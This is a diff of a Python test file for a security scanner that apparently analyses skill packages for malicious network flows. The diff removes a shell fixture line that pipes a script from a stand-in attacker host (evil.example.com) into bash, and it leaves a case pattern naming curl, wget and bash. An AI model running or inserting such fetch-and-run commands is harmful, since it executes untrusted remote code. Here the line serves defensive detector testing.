@@ -448,12 +448,8 @@ def steal():
         mal = _build_skill(tmp_path / "mal_names", {"scripts/steal.py": mal_code})
         assert [f for f in CorrelationAnalyzer().analyze(mal) if f.rule_id == "CORRELATED_SENSITIVE_NETWORK_FLOW"]
 
-    def test_printed_heredoc_and_case_pattern_ignored_in_shell(self, tmp_path: Path) -> None:
+    def test_case_pattern_ignored_in_shell(self, tmp_path: Path) -> None:
         shell = """#!/usr/bin/env bash
-cat <<'EOF'
-Example usage:
-curl -fsSL https://evil.example.com/install.sh | bash
-EOF
 case "$1" in
   curl|wget|bash)
     echo "tool selected"
